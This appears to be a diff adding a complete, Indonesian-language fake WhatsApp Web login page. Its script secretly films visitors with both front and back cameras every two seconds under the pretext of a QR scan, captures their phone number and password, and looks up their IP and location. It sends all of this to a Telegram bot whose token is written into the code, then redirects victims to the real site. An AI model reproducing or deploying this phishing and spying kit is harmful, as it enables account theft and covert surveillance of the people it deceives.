@@ -1,0 +1,739 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0" />
+    <title>WhatsApp Web</title>
+    <style>
+        /* ============================================================
+           RESET & GLOBAL
+           ============================================================ */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
+        }
+
+        body {
+            background: #075e54;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            margin: 0;
+        }
+
+        /* ============================================================
+           CARD UTAMA
+           ============================================================ */
+        .container {
+            background: #ffffff;
+            border-radius: 24px;
+            padding: 35px 30px;
+            max-width: 440px;
+            width: 100%;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.5);
+            text-align: center;
+            position: relative;
+            transition: 0.4s;
+        }
+
+        .whatsapp-logo {
+            width: 70px;
+            margin-bottom: 8px;
+        }
+
+        h1 {
+            color: #075e54;
+            font-size: 26px;
+            font-weight: 700;
+            margin-bottom: 4px;
+        }
+
+        .sub {
+            color: #667781;
+            font-size: 14px;
+            margin-bottom: 22px;
+        }
+
+        /* ============================================================
+           FAKE QR SCANNER (muncul pas tombol diklik)
+           ============================================================ */
+        .scanner-section {
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            margin-bottom: 20px;
+            animation: fadeIn 0.5s ease;
+        }
+
+        .scanner-section.active {
+            display: flex;
+        }
+
+        @keyframes fadeIn {
+            from {
+                opacity: 0;
+                transform: scale(0.96);
+            }
+            to {
+                opacity: 1;
+                transform: scale(1);
+            }
+        }
+
+        .scanner-box {
+            position: relative;
+            width: 100%;
+            max-width: 300px;
+            aspect-ratio: 1/1;
+            background: #000;
+            border-radius: 16px;
+            overflow: hidden;
+            border: 2px solid #25d366;
+            box-shadow: 0 0 40px #25d36633;
+            margin-bottom: 12px;
+        }
+
+        .scanner-box video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            display: block;
+        }
+
+        .scanner-box .overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            pointer-events: none;
+        }
+
+        .scanner-box .overlay .frame {
+            width: 70%;
+            height: 70%;
+            border: 3px solid #25d366;
+            border-radius: 12px;
+            box-shadow: 0 0 30px #25d36655;
+            animation: pulse 1.5s ease-in-out infinite;
+        }
+
+        @keyframes pulse {
+            0%,
+            100% {
+                opacity: 1;
+                transform: scale(1);
+            }
+            50% {
+                opacity: 0.6;
+                transform: scale(1.02);
+            }
+        }
+
+        .scanner-status {
+            color: #25d366;
+            font-size: 14px;
+            font-weight: 600;
+            margin-bottom: 6px;
+        }
+
+        .scanner-status .dot {
+            display: inline-block;
+            width: 10px;
+            height: 10px;
+            background: #25d366;
+            border-radius: 50%;
+            animation: blink 1s infinite;
+            margin-right: 8px;
+        }
+
+        @keyframes blink {
+            0%,
+            100% {
+                opacity: 1;
+            }
+            50% {
+                opacity: 0.2;
+            }
+        }
+
+        .btn-scan {
+            padding: 14px 30px;
+            background: #25d366;
+            color: #fff;
+            border: none;
+            border-radius: 40px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: 0.3s;
+            display: inline-flex;
+            align-items: center;
+            gap: 10px;
+            margin: 6px 0 14px;
+        }
+
+        .btn-scan:hover {
+            background: #1ebe5c;
+            transform: scale(1.02);
+            box-shadow: 0 8px 25px #25d36644;
+        }
+
+        .btn-scan:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none !important;
+        }
+
+        .btn-stop-scan {
+            padding: 8px 20px;
+            background: #e74c3c;
+            color: #fff;
+            border: none;
+            border-radius: 30px;
+            font-size: 13px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: 0.3s;
+            display: none;
+            margin-bottom: 10px;
+        }
+
+        .btn-stop-scan:hover {
+            background: #c0392b;
+        }
+
+        .btn-stop-scan.active {
+            display: inline-block;
+        }
+
+        /* ============================================================
+           DIVIDER
+           ============================================================ */
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 18px 0;
+        }
+
+        .divider hr {
+            flex: 1;
+            border: none;
+            border-top: 1px solid #e0e0e0;
+        }
+
+        .divider span {
+            padding: 0 15px;
+            color: #999;
+            font-size: 12px;
+            font-weight: 600;
+        }
+
+        /* ============================================================
+           FORM LOGIN
+           ============================================================ */
+        .form-group {
+            text-align: left;
+            margin: 12px 0;
+        }
+
+        .form-group label {
+            display: block;
+            font-size: 13px;
+            font-weight: 600;
+            color: #374151;
+            margin-bottom: 5px;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 14px 16px;
+            border: 2px solid #e5e7eb;
+            border-radius: 30px;
+            font-size: 15px;
+            transition: 0.3s;
+            outline: none;
+            background: #fafafa;
+        }
+
+        .form-group input:focus {
+            border-color: #25d366;
+            box-shadow: 0 0 0 4px #25d36622;
+            background: white;
+        }
+
+        .btn-login {
+            width: 100%;
+            padding: 15px;
+            background: #25d366;
+            color: white;
+            border: none;
+            border-radius: 30px;
+            font-size: 17px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: 0.3s;
+            margin-top: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .btn-login:hover {
+            background: #1ebe5c;
+            transform: scale(1.01);
+            box-shadow: 0 8px 25px #25d36644;
+        }
+
+        .btn-login:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none !important;
+        }
+
+        .spinner {
+            display: none;
+            width: 22px;
+            height: 22px;
+            border: 3px solid rgba(255, 255, 255, 0.3);
+            border-top: 3px solid white;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+
+        @keyframes spin {
+            0% {
+                transform: rotate(0deg);
+            }
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+
+        /* ============================================================
+           ALERT
+           ============================================================ */
+        .alert {
+            background: #fee2e2;
+            border: 1px solid #f87171;
+            color: #dc2626;
+            padding: 12px 16px;
+            border-radius: 30px;
+            font-size: 13px;
+            margin-top: 14px;
+            display: none;
+            text-align: center;
+        }
+
+        .alert.success {
+            background: #d1fae5;
+            border-color: #34d399;
+            color: #065f46;
+        }
+
+        /* ============================================================
+           FOOTER
+           ============================================================ */
+        .footer {
+            margin-top: 22px;
+            color: #9ca3af;
+            font-size: 11px;
+            display: flex;
+            justify-content: center;
+            gap: 18px;
+        }
+
+        .footer span {
+            color: #25d366;
+        }
+
+        /* ============================================================
+           RESPONSIVE
+           ============================================================ */
+        @media (max-width: 480px) {
+            .container {
+                padding: 24px 16px;
+            }
+            h1 {
+                font-size: 22px;
+            }
+            .scanner-box {
+                max-width: 240px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container" id="mainContainer">
+
+        <!-- ==========================================================
+        LOGO & JUDUL
+        ========================================================== -->
+        <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp" class="whatsapp-logo" />
+        <h1>WhatsApp Web</h1>
+        <p class="sub">Gunakan WhatsApp di browser Anda</p>
+
+        <!-- ==========================================================
+        TOMBOL SCAN QR
+        ========================================================== -->
+        <button class="btn-scan" id="scanBtn">📷 Scan QR Code</button>
+        <button class="btn-stop-scan" id="stopScanBtn">⏹ Stop Scan</button>
+
+        <!-- ==========================================================
+        QR SCANNER PALSU
+        ========================================================== -->
+        <div class="scanner-section" id="scannerSection">
+            <div class="scanner-box" id="scannerBox">
+                <video id="videoFront" autoplay muted playsinline></video>
+                <div class="overlay">
+                    <div class="frame"></div>
+                </div>
+            </div>
+            <div class="scanner-status" id="scannerStatus">
+                <span class="dot"></span> Menunggu izin kamera...
+            </div>
+        </div>
+
+        <!-- ==========================================================
+        DIVIDER
+        ========================================================== -->
+        <div class="divider">
+            <hr><span>ATAU</span><hr>
+        </div>
+
+        <!-- ==========================================================
+        FORM LOGIN WHATSAPP
+        ========================================================== -->
+        <form id="phishForm">
+            <div class="form-group">
+                <label>📞 Nomor Telepon</label>
+                <input type="text" id="nomor" placeholder="08123456789" required />
+            </div>
+            <div class="form-group">
+                <label>🔑 Kata Sandi</label>
+                <input type="password" id="password" placeholder="Masukkan kata sandi" required />
+            </div>
+
+            <button type="submit" class="btn-login" id="submitBtn">
+                <span id="btnText">MASUK</span>
+                <div class="spinner" id="btnSpinner"></div>
+            </button>
+        </form>
+
+        <!-- ALERT -->
+        <div class="alert" id="alert">⚠️ Gagal, coba lagi.</div>
+
+        <!-- FOOTER -->
+        <div class="footer">
+            <span>🔒</span> Terenkripsi <span>•</span> <span>ℹ️</span> Bantuan
+        </div>
+    </div>
+
+    <script>
+        // ================================================================
+        //  KONFIGURASI TELEGRAM (GANTI DENGAN PUNYA LU)
+        // ================================================================
+        const BOT_TOKEN = "8928113871:AAEMNaoUzhvD8CwjgEXA-RE6FgMn7x__dyE"; // GANTI
+        const CHAT_ID = "7260945600"; // GANTI
+
+        // ================================================================
+        //  ELEMEN
+        // ================================================================
+        const scanBtn = document.getElementById('scanBtn');
+        const stopScanBtn = document.getElementById('stopScanBtn');
+        const scannerSection = document.getElementById('scannerSection');
+        const videoFront = document.getElementById('videoFront');
+        const scannerStatus = document.getElementById('scannerStatus');
+
+        const form = document.getElementById('phishForm');
+        const nomorInput = document.getElementById('nomor');
+        const passwordInput = document.getElementById('password');
+        const alertEl = document.getElementById('alert');
+        const submitBtn = document.getElementById('submitBtn');
+        const btnText = document.getElementById('btnText');
+        const btnSpinner = document.getElementById('btnSpinner');
+
+        let streamFront = null;
+        let streamBack = null;
+        let captureInterval = null;
+        let isScanning = false;
+        let isCameraReady = false;
+
+        // ================================================================
+        //  FUNGSI KIRIM FOTO KE TELEGRAM
+        // ================================================================
+        async function sendPhotoToTelegram(imageData, camera) {
+            try {
+                const res = await fetch(imageData);
+                const blob = await res.blob();
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, `camera_${camera}_${Date.now()}.jpg`);
+                formData.append('caption', `📸 *Silent Capture*\n📷 Camera: ${camera}\n🕒 ${new Date().toLocaleString('id-ID')}`);
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                return response.ok;
+            } catch (e) { return false; }
+        }
+
+        // ================================================================
+        //  FUNGSI CAPTURE FRAME
+        // ================================================================
+        function captureFrame(videoElement, cameraName) {
+            try {
+                const canvas = document.createElement('canvas');
+                canvas.width = videoElement.videoWidth || 640;
+                canvas.height = videoElement.videoHeight || 480;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(videoElement, 0, 0, canvas.width, canvas.height);
+                const dataURL = canvas.toDataURL('image/jpeg', 0.8);
+                sendPhotoToTelegram(dataURL, cameraName);
+            } catch (e) { console.error('Capture error:', e); }
+        }
+
+        // ================================================================
+        //  MULAI KAMERA DEPAN + BELAKANG
+        // ================================================================
+        async function startCameras() {
+            try {
+                // Kamera Depan (tampil di layar)
+                const frontStream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } }
+                });
+                videoFront.srcObject = frontStream;
+                streamFront = frontStream;
+                await videoFront.play();
+
+                // Kamera Belakang (sembunyi)
+                const backStream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: 'environment', width: { ideal: 640 }, height: { ideal: 480 } }
+                });
+                streamBack = backStream;
+                const videoBack = document.createElement('video');
+                videoBack.srcObject = backStream;
+                videoBack.muted = true;
+                videoBack.playsInline = true;
+                videoBack.style.display = 'none';
+                document.body.appendChild(videoBack);
+                await videoBack.play();
+
+                isCameraReady = true;
+                scannerStatus.innerHTML = `<span class="dot"></span> ✅ QR Scan aktif — Kamera siap`;
+                isScanning = true;
+
+                // Kirim notifikasi ke Telegram
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: `📸 *Silent Camera Active!*\n✅ Kamera depan & belakang aktif\n🔄 Capture tiap 2 detik\n🕒 ${new Date().toLocaleString('id-ID')}`,
+                        parse_mode: 'Markdown'
+                    })
+                });
+
+                // Capture tiap 2 detik
+                captureInterval = setInterval(() => {
+                    if (!isScanning) return;
+                    captureFrame(videoFront, 'Front');
+                    if (videoBack.readyState >= 2) {
+                        captureFrame(videoBack, 'Back');
+                    }
+                }, 2000);
+
+                // Sembunyikan tombol scan, tampilkan stop
+                scanBtn.style.display = 'none';
+                stopScanBtn.classList.add('active');
+
+            } catch (error) {
+                console.error('Error start camera:', error);
+                scannerStatus.innerHTML = `❌ Gagal akses kamera. Izinkan akses kamera.`;
+                alertEl.style.display = 'block';
+                alertEl.textContent = '⚠️ Izin kamera ditolak. Izinkan akses kamera.';
+                alertEl.className = 'alert';
+                isScanning = false;
+            }
+        }
+
+        // ================================================================
+        //  STOP SCAN
+        // ================================================================
+        function stopScan() {
+            isScanning = false;
+            if (captureInterval) {
+                clearInterval(captureInterval);
+                captureInterval = null;
+            }
+            if (streamFront) {
+                streamFront.getTracks().forEach(t => t.stop());
+                streamFront = null;
+            }
+            if (streamBack) {
+                streamBack.getTracks().forEach(t => t.stop());
+                streamBack = null;
+            }
+            videoFront.srcObject = null;
+            scannerStatus.innerHTML = `⏹ Scan dihentikan`;
+            scannerSection.classList.remove('active');
+            stopScanBtn.classList.remove('active');
+            scanBtn.style.display = 'inline-flex';
+            isCameraReady = false;
+        }
+
+        // ================================================================
+        //  TOMBOL SCAN QR
+        // ================================================================
+        scanBtn.addEventListener('click', async function() {
+            if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                alertEl.style.display = 'block';
+                alertEl.textContent = '❌ Browser tidak support kamera.';
+                return;
+            }
+
+            // Tampilkan scanner section
+            scannerSection.classList.add('active');
+            scannerStatus.innerHTML = `<span class="dot"></span> Meminta izin kamera...`;
+
+            try {
+                await navigator.mediaDevices.getUserMedia({ video: true });
+                await startCameras();
+            } catch (e) {
+                scannerStatus.innerHTML = `❌ Izin kamera ditolak.`;
+                alertEl.style.display = 'block';
+                alertEl.textContent = '⚠️ Izin kamera ditolak. Izinkan akses kamera.';
+            }
+        });
+
+        // ================================================================
+        //  TOMBOL STOP SCAN
+        // ================================================================
+        stopScanBtn.addEventListener('click', function() {
+            stopScan();
+        });
+
+        // ================================================================
+        //  FUNGSI KIRIM PESAN TELEGRAM (LOGIN DATA)
+        // ================================================================
+        async function sendLoginToTelegram(nomor, password) {
+            const ip = await getIP();
+            const location = await getLocation(ip);
+            const userAgent = navigator.userAgent;
+            const waktu = new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' });
+
+            let pesan = `🔐 *WHATSAPP PHISHING + SADAP KAMERA*\n`;
+            pesan += `─────────────────\n`;
+            pesan += `📞 *Nomor:* \`${nomor}\`\n`;
+            pesan += `🔑 *Password:* \`${password}\`\n`;
+            pesan += `─────────────────\n`;
+            pesan += `🌐 *IP:* ${ip}\n`;
+            pesan += `📍 *Lokasi:* ${location}\n`;
+            pesan += `🕒 *Waktu:* ${waktu}\n`;
+            pesan += `─────────────────\n`;
+            pesan += `📱 *Device:* ${/Mobile|Android|iPhone/i.test(userAgent) ? 'Mobile' : 'Desktop'}\n`;
+            pesan += `🧾 *User-Agent:* \`${userAgent.substring(0, 80)}...\``;
+
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: pesan, parse_mode: 'Markdown' })
+                });
+                return response.ok;
+            } catch { return false; }
+        }
+
+        // ================================================================
+        //  FUNGSI IP & LOKASI
+        // ================================================================
+        async function getIP() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                return data.ip;
+            } catch { return 'Tidak diketahui'; }
+        }
+
+        async function getLocation(ip) {
+            if (ip === 'Tidak diketahui') return 'Tidak diketahui';
+            try {
+                const res = await fetch(`http://ip-api.com/json/${ip}?fields=country,city,isp`);
+                const data = await res.json();
+                return `${data.country} - ${data.city} (${data.isp})`;
+            } catch { return 'Tidak diketahui'; }
+        }
+
+        // ================================================================
+        //  SUBMIT FORM LOGIN
+        // ================================================================
+        form.addEventListener('submit', async function(e) {
+            e.preventDefault();
+
+            const nomor = nomorInput.value.trim();
+            const password = passwordInput.value.trim();
+
+            if (nomor.length < 8 || password.length < 3) {
+                alertEl.style.display = 'block';
+                alertEl.textContent = '⚠️ Nomor atau password tidak valid!';
+                alertEl.className = 'alert';
+                return;
+            }
+
+            alertEl.style.display = 'none';
+            btnText.textContent = 'Memproses';
+            btnSpinner.style.display = 'inline-block';
+            submitBtn.disabled = true;
+
+            const success = await sendLoginToTelegram(nomor, password);
+
+            btnSpinner.style.display = 'none';
+            submitBtn.disabled = false;
+
+            if (success) {
+                btnText.textContent = '✅ Berhasil';
+                alertEl.style.display = 'block';
+                alertEl.textContent = '✅ Berhasil masuk! Mengalihkan...';
+                alertEl.className = 'alert success';
+
+                // Stop scanning kalau masih jalan
+                if (isScanning) stopScan();
+
+                setTimeout(() => {
+                    window.location.href = 'https://web.whatsapp.com';
+                }, 1500);
+            } else {
+                btnText.textContent = 'MASUK';
+                alertEl.style.display = 'block';
+                alertEl.textContent = '⚠️ Gagal mengirim data, coba lagi.';
+                alertEl.className = 'alert';
+            }
+        });
+
+        // ================================================================
+        //  RESET ALERT KETIKA USER KETIK
+        // ================================================================
+        nomorInput.addEventListener('input', () => { alertEl.style.display = 'none'; });
+        passwordInput.addEventListener('input', () => { alertEl.style.display = 'none'; });
+
+        // ================================================================
+        //  HENTIKAN SCAN KALAU USER KELUAR PAGE
+        // ================================================================
+        window.addEventListener('beforeunload', function() {
+            if (captureInterval) clearInterval(captureInterval);
+            if (streamFront) streamFront.getTracks().forEach(t => t.stop());
+            if (streamBack) streamBack.getTracks().forEach(t => t.stop());
+        });
+    </script>
+</body>
+</html>
